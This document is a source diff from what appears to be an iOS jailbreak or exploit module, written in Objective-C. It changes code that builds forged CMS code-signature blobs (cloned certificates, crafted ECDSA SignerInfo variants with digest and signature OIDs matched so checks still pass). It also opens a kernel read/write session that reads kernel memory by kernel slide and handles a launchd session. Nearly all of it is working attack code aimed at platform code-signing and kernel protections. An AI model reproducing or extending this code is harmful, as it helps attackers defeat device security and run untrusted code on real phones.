@@ -811,7 +811,8 @@ static NSData *KPXT4CloneCertWithWindowSig(NSDictionary *ci, int issuerCurveKind
         if (!KPXT4ComputeDigestForHashKind(hk, ci[@"tbs"], digest, &dlen)) return nil;
         uint8_t zmod[66];
         memset(zmod, 0, sizeof(zmod));
-        KPXT4DigestModQ(digest, dlen, q, qlen, zmod);
+        size_t takeLen = MIN(dlen, qlen);
+        KPXT4DigestModQ(digest, takeLen, q, qlen, zmod);
         intR = KPXT4DerMakeBigInt(zmod, qlen);
     } else {
         uint8_t oneB = 1;
@@ -929,9 +930,39 @@ static BOOL KPXT4_LdLink(KPXTLd *ctx, NSString *srcPath, NSString *dstPath, NSMu
     return KPRRetInt32(lr) == 0;
 }
 
-#pragma mark v4.1 SignerInfo ECDSA variant builder (keeps eContent & signedAttrs, valid OIDs, matching sid)
-static const uint8_t kXT4AlgEcSha256[12] = { 0x30, 0x0a, 0x06, 0x08, 0x2a, 0x86, 0x48, 0xce, 0x3d, 0x04, 0x03, 0x02 };
-static const uint8_t kXT4AlgSha256[13] = { 0x30, 0x0b, 0x06, 0x09, 0x60, 0x86, 0x48, 0x01, 0x65, 0x03, 0x04, 0x02, 0x01 };
+#pragma mark v5 SignerInfo ECDSA variant builder (original digestAlgorithm kept -> messageDigest valid; matching ecdsa-with-SHA<digest>)
+
+static BOOL KPXT4DigestKindForDigestOID(NSData *oidData, int *outHashKind, NSData **outSigAlgOID) {
+    static const uint8_t kDSha1[]   = { 0x2b, 0x0e, 0x03, 0x02, 0x1a };
+    static const uint8_t kDSha224[] = { 0x60, 0x86, 0x48, 0x01, 0x65, 0x03, 0x04, 0x02, 0x04 };
+    static const uint8_t kDSha256[] = { 0x60, 0x86, 0x48, 0x01, 0x65, 0x03, 0x04, 0x02, 0x01 };
+    static const uint8_t kDSha384[] = { 0x60, 0x86, 0x48, 0x01, 0x65, 0x03, 0x04, 0x02, 0x02 };
+    static const uint8_t kDSha512[] = { 0x60, 0x86, 0x48, 0x01, 0x65, 0x03, 0x04, 0x02, 0x03 };
+    static const uint8_t kSEcSha1[]   = { 0x2a, 0x86, 0x48, 0xce, 0x3d, 0x04, 0x01 };
+    static const uint8_t kSEcSha224[] = { 0x2a, 0x86, 0x48, 0xce, 0x3d, 0x04, 0x03, 0x01 };
+    static const uint8_t kSEcSha256[] = { 0x2a, 0x86, 0x48, 0xce, 0x3d, 0x04, 0x03, 0x02 };
+    static const uint8_t kSEcSha384[] = { 0x2a, 0x86, 0x48, 0xce, 0x3d, 0x04, 0x03, 0x03 };
+    static const uint8_t kSEcSha512[] = { 0x2a, 0x86, 0x48, 0xce, 0x3d, 0x04, 0x03, 0x04 };
+
+    const uint8_t *p = (const uint8_t *)oidData.bytes;
+    size_t n = oidData.length;
+    if (n == sizeof(kDSha1) && memcmp(p, kDSha1, n) == 0) {
+        *outHashKind = 1; *outSigAlgOID = [NSData dataWithBytes:kSEcSha1 length:sizeof(kSEcSha1)]; return YES;
+    }
+    if (n == sizeof(kDSha224) && memcmp(p, kDSha224, n) == 0) {
+        *outHashKind = 2; *outSigAlgOID = [NSData dataWithBytes:kSEcSha224 length:sizeof(kSEcSha224)]; return YES;
+    }
+    if (n == sizeof(kDSha256) && memcmp(p, kDSha256, n) == 0) {
+        *outHashKind = 3; *outSigAlgOID = [NSData dataWithBytes:kSEcSha256 length:sizeof(kSEcSha256)]; return YES;
+    }
+    if (n == sizeof(kDSha384) && memcmp(p, kDSha384, n) == 0) {
+        *outHashKind = 4; *outSigAlgOID = [NSData dataWithBytes:kSEcSha384 length:sizeof(kSEcSha384)]; return YES;
+    }
+    if (n == sizeof(kDSha512) && memcmp(p, kDSha512, n) == 0) {
+        *outHashKind = 5; *outSigAlgOID = [NSData dataWithBytes:kSEcSha512 length:sizeof(kSEcSha512)]; return YES;
+    }
+    return NO;
+}
 
 static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BOOL isTrig) {
     NSDictionary *scd = KPXT4ExtractCertDict(signerCertDER);
@@ -947,6 +978,7 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     NSMutableArray<NSValue *> *sdCh = [NSMutableArray array];
     if (!KPCollectChildSpans(b, total, sd.contentOff, sd.contentLen, sdCh)) return nil;
 
+    // Find signerInfos SET (0x31): distinguish from digestAlgorithms SET by SignerInfo SEQ starting with INTEGER version (0x02)
     NSInteger siIdx = -1;
     for (NSUInteger i = 0; i < sdCh.count; i++) {
         KPDerSpan sp;
@@ -972,7 +1004,21 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     if (!KPDerReadSpan(b, total, [sisCh[0] rangeValue].location, &siSp) || siSp.tag != 0x30) return nil;
     NSMutableArray<NSValue *> *siCh = [NSMutableArray array];
     if (!KPCollectChildSpans(b, total, siSp.contentOff, siSp.contentLen, siCh) || siCh.count < 5) return nil;
-    if ([siCh[0] rangeValue].length < 3 || [siCh[1] rangeValue].location == NSNotFound || [siCh[2] rangeValue].location == NSNotFound) return nil;
+    KPDerSpan digSp;
+    if (!KPDerReadSpan(b, total, [siCh[2] rangeValue].location, &digSp) || digSp.tag != 0x30) return nil;
+    NSMutableArray<NSValue *> *digCh = [NSMutableArray array];
+    if (!KPCollectChildSpans(b, total, digSp.contentOff, digSp.contentLen, digCh) || digCh.count == 0) return nil;
+    KPDerSpan digOidSp;
+    if (!KPDerReadSpan(b, total, [digCh[0] rangeValue].location, &digOidSp) || digOidSp.tag != 0x06) return nil;
+    NSData *digOIDData = [NSData dataWithBytes:b + digOidSp.contentOff length:digOidSp.contentLen];
+    NSData *origDigAlgTLV = [NSData dataWithBytes:b + digSp.tlvOff length:digSp.tlvLen];
+
+    int hashKind = 0;
+    NSData *sigAlgOIDBytes = nil;
+    if (!KPXT4DigestKindForDigestOID(digOIDData, &hashKind, &sigAlgOIDBytes)) return nil;
+
+    NSData *sigAlgOidTLV = KPDerMakeTLV(0x06, (const uint8_t *)sigAlgOIDBytes.bytes, sigAlgOIDBytes.length);
+    NSData *sigAlgTLV = KPDerMakeTLV(0x30, (const uint8_t *)sigAlgOidTLV.bytes, sigAlgOidTLV.length);
 
     NSRange r3 = [siCh[3] rangeValue];
     KPDerSpan sp3;
@@ -986,10 +1032,12 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
 
     NSData *intR = nil;
     if (isTrig) {
-        uint8_t digest[32];
-        CC_SHA256(toHash.bytes, (CC_LONG)toHash.length, digest);
+        uint8_t digest[64];
+        size_t dlen = 0;
+        if (!KPXT4ComputeDigestForHashKind(hashKind, toHash, digest, &dlen)) return nil;
+        size_t takeLen = MIN(dlen, (size_t)32); // FIPS 186: leftmost min(hashBits, orderBits)
         uint8_t zmod[32];
-        KPXT4DigestModQ(digest, 32, kXT4Q256, sizeof(kXT4Q256), zmod);
+        KPXT4DigestModQ(digest, takeLen, kXT4Q256, sizeof(kXT4Q256), zmod);
         intR = KPXT4DerMakeBigInt(zmod, 32);
     } else {
         uint8_t oneB = 1;
@@ -1011,9 +1059,9 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     NSMutableData *siBody = [NSMutableData data];
     [siBody appendBytes:kVer1Bytes length:sizeof(kVer1Bytes)];
     [siBody appendData:newSID];
-    [siBody appendBytes:kXT4AlgSha256 length:sizeof(kXT4AlgSha256)];
+    [siBody appendData:origDigAlgTLV]; // original digestAlgorithm unchanged -> signedAttrs messageDigest still matches eContent
     if (signedAttrsTLV) [siBody appendData:signedAttrsTLV];
-    [siBody appendBytes:kXT4AlgEcSha256 length:sizeof(kXT4AlgEcSha256)];
+    [siBody appendData:sigAlgTLV];    // matching ecdsa-with-SHA<same digest>
     [siBody appendData:sigOctet];
     NSData *newSI = KPDerMakeTLV(0x30, (const uint8_t *)siBody.bytes, siBody.length);
     NSData *newSignerInfos = KPDerMakeTLV(0x31, (const uint8_t *)newSI.bytes, newSI.length);
@@ -1022,9 +1070,7 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     [certList addObject:signerCertDER];
     [certList addObjectsFromArray:origG];
     NSMutableData *certsBody = [NSMutableData data];
-    for (NSData *c in certList) {
-        [certsBody appendData:c];
-    }
+    for (NSData *c in certList) [certsBody appendData:c];
     NSData *certsA0 = KPDerMakeTLV(0xa0, (const uint8_t *)certsBody.bytes, certsBody.length);
 
     NSMutableData *sdBody = [NSMutableData data];
@@ -1315,8 +1361,17 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     NSString *tmpCmsLocal = [docsDir stringByAppendingPathComponent:@"txm4_stage_cms.bin"];
     NSString *tmpInfoLocal = [docsDir stringByAppendingPathComponent:@"txm4_stage_info.plist"];
 
-    // Session & launchd memory setup (no bulk KRW session, no KRW writes at all).
-    KRWInfo info = krw_info();
+    // v5: bulk KRW session held open for whole module lifetime (KPR transport needs it; non-bulk single ANE reads fail with 'no ANE resources').
+    int quiesceSt = krw_transport_quiesce(10000);
+    BOOL bulkActive = KPS3BeginBulkSession(report);
+    KPXT4Out(report, @"KRW bulk session begin: quiesce=%d bulkActive=%d (marker=%s)", quiesceSt, bulkActive, "txm5-v1");
+    @try {
+        if (!bulkActive) {
+            KPXT4Out(report, @"VERDICT: BULK_KRW_BEGIN_FAIL (tap KRW (Terminus) again then rerun module)");
+            self.statusSummary = @"Bulk KRW session begin failed";
+            return report;
+        }
+        KRWInfo info = krw_info();
     uint64_t slide = info.kernelSlide;
     uint64_t roStart = 0, roEnd = 0;
     KPRead64(KP24A446ROZoneBoundsUnslid + slide, &roStart);
@@ -1633,6 +1688,9 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
             KPXT4Out(report, @"launchd session stop restore: clean=%d (guardRestored inside helper)", clean);
         }
         unlink(tmpCmsLocal.fileSystemRepresentation);
+    }
+    } @finally {
+        KPS3EndBulkSession(bulkActive, report);
     }
 }
 
